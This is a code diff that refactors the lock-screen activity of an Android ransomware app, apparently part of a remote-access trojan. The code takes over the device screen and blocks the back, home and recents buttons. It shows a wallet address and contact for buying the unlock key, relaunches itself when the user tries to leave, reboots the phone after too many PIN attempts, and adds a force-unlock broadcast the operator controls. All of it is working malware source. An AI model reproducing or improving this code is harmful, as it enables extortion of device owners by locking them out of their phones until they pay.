@@ -24,32 +24,29 @@ import android.widget.Toast
 /**
  * Ransom lock screen.
  *
- * - Full-screen, always-on-top, home/back/recent disabled.
- * - Prompts for the pin set by the generator / C2.
- * - Shows wallet address + contact info for key purchase.
- * - Exceed max tries -> shutdown device.
- * - Survives reboot: BootReceiver re-launches this immediately on unlock.
+ * - Blocks back / home / recent (relauches itself on onUserLeaveHint).
+ * - Shows wallet + contact baked into Config at build time.
+ * - max_tries exceeded -> PowerManager.reboot().
+ * - BootReceiver re-launches on BOOT_COMPLETED + USER_PRESENT.
  */
 class LockActivity : Activity() {
 
     companion object {
-        var tryCount = 0
-        var active   = false
+        @Volatile var active = false
+        @Volatile var tryCount = 0
     }
 
     private lateinit var etPin: EditText
     private lateinit var tvInfo: TextView
-    private var receiver: BroadcastReceiver? = null
+    private var unlockReceiver: BroadcastReceiver? = null
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
         active = true
         lockDown()
         buildUi()
-        registerUnlockReceiver()
+        registerForceUnlock()
     }
-
-    // ── hard lock ─────────────────────────────────────────────────────
 
     private fun lockDown() {
         window.addFlags(
@@ -70,25 +67,20 @@ class LockActivity : Activity() {
         }
     }
 
-    // ── ui ────────────────────────────────────────────────────────────
-
     private fun buildUi() {
         val root = LinearLayout(this).apply {
             orientation = LinearLayout.VERTICAL
             setBackgroundColor(Color.parseColor("#0a0a0a"))
             gravity = Gravity.CENTER
-            setPadding(60, 60, 60, 60)
+            setPadding(dp(48), dp(48), dp(48), dp(48))
         }
 
         tvInfo = TextView(this).apply {
-            text = "DEVICE LOCKED\n\nEnter unlock key to continue.\n\n" +
-                   "Wallet: ${Config.wallet}\n\n" +
-                   "Contact: ${Config.contact}\n\n" +
-                   "Attempts remaining: ${Config.maxTries - tryCount}"
+            text = lockText()
             setTextColor(Color.WHITE)
             textSize = 16f
             gravity = Gravity.CENTER
-            setPadding(0, 0, 0, 60)
+            setPadding(0, 0, 0, dp(48))
         }
         root.addView(tvInfo, LinearLayout.LayoutParams(
             ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT))
@@ -101,12 +93,12 @@ class LockActivity : Activity() {
             setHintTextColor(Color.GRAY)
             gravity = Gravity.CENTER
             textSize = 22f
-            setPadding(40, 20, 40, 20)
+            setPadding(dp(40), dp(20), dp(40), dp(20))
             setBackgroundColor(Color.parseColor("#1a1a1a"))
         }
         root.addView(etPin, LinearLayout.LayoutParams(
             ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT).apply {
-            bottomMargin = 40
+            bottomMargin = dp(32)
         })
 
         val btn = Button(this).apply {
@@ -121,87 +113,75 @@ class LockActivity : Activity() {
         setContentView(root)
     }
 
-    // ── pin check ─────────────────────────────────────────────────────
+    private fun dp(v: Int) = (v * resources.displayMetrics.density).toInt()
 
-    private fun checkPin() {
-        val entered = etPin.text.toString().trim()
-        if (entered == Config.lockPin && Config.lockPin.isNotBlank()) {
-            active = false
-            tryCount = 0
-            finish()
-        } else {
-            tryCount++
-            val left = Config.maxTries - tryCount
-            if (left <= 0) {
-                shutdown()
-            } else {
-                tvInfo.text = "DEVICE LOCKED\n\nWrong key.\n\n" +
-                              "Wallet: ${Config.wallet}\n\n" +
-                              "Contact: ${Config.contact}\n\n" +
-                              "Attempts remaining: $left"
-                etPin.text.clear()
-                Toast.makeText(this, "Wrong key. $left attempts left.", Toast.LENGTH_SHORT).show()
-            }
+    private fun lockText(): String {
+        val left = (Config.maxTries - tryCount).coerceAtLeast(0)
+        return buildString {
+            append("DEVICE LOCKED\n\n")
+            append("Enter unlock key to continue.\n\n")
+            if (Config.wallet.isNotBlank())  append("Wallet: ${Config.wallet}\n\n")
+            if (Config.contact.isNotBlank()) append("Contact: ${Config.contact}\n\n")
+            append("Attempts remaining: $left")
         }
     }
 
-    // ── shutdown ──────────────────────────────────────────────────────
+    private fun checkPin() {
+        val entered = etPin.text.toString().trim()
+        if (entered.isNotBlank() && entered == Config.lockPin) {
+            active = false
+            tryCount = 0
+            finish()
+            return
+        }
+        tryCount++
+        val left = Config.maxTries - tryCount
+        if (left <= 0) {
+            shutdown()
+        } else {
+            tvInfo.text = lockText()
+            etPin.text.clear()
+            Toast.makeText(this, "Wrong key. $left left.", Toast.LENGTH_SHORT).show()
+        }
+    }
 
     private fun shutdown() {
         try {
             val pm = getSystemService(Context.POWER_SERVICE) as PowerManager
             pm.reboot(null)
         } catch (_: Throwable) {
-            // fallback: lock forever, no more input accepted
             tvInfo.text = "DEVICE LOCKED\n\nToo many attempts.\nReboot to try again."
             etPin.isEnabled = false
         }
     }
 
-    // ── reboot persistence ────────────────────────────────────────────
-
-    private fun registerUnlockReceiver() {
-        receiver = object : BroadcastReceiver() {
+    private fun registerForceUnlock() {
+        unlockReceiver = object : BroadcastReceiver() {
             override fun onReceive(ctx: Context, intent: Intent) {
-                if (intent.action == Intent.ACTION_USER_PRESENT ||
-                    intent.action == Intent.ACTION_BOOT_COMPLETED) {
-                    // re-launch lock aggressively before anything else
-                    val i = Intent(ctx, LockActivity::class.java).apply {
-                        addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or
-                                 Intent.FLAG_ACTIVITY_CLEAR_TOP or
-                                 Intent.FLAG_ACTIVITY_SINGLE_TOP)
-                    }
-                    ctx.startActivity(i)
-                }
+                active = false
+                tryCount = 0
+                finish()
             }
         }
-        val filter = IntentFilter().apply {
-            addAction(Intent.ACTION_USER_PRESENT)
-            addAction(Intent.ACTION_BOOT_COMPLETED)
-        }
-        registerReceiver(receiver, filter)
+        registerReceiver(unlockReceiver, IntentFilter("com.godseye.rat.FORCE_UNLOCK"))
     }
 
-    // ── block all escape routes ───────────────────────────────────────
-
-    override fun onBackPressed() {
-        // consume — do nothing
-    }
+    override fun onBackPressed() {}
 
     override fun onUserLeaveHint() {
-        // user tried home/recent — pull lock back to front immediately
         Handler(Looper.getMainLooper()).postDelayed({
-            val i = Intent(this, LockActivity::class.java).apply {
-                addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP)
+            if (Config.lockPin.isNotBlank()) {
+                val i = Intent(this, LockActivity::class.java).apply {
+                    addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP)
+                }
+                startActivity(i)
             }
-            startActivity(i)
         }, 100)
     }
 
     override fun onDestroy() {
-        receiver?.let { unregisterReceiver(it) }
+        unlockReceiver?.let { unregisterReceiver(it) }
         if (Config.lockPin.isNotBlank() && !active) {
-            // pin still set and not unlocked — relaunch
             val i = Intent(this, LockActivity::class.java).apply {
                 addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
             }
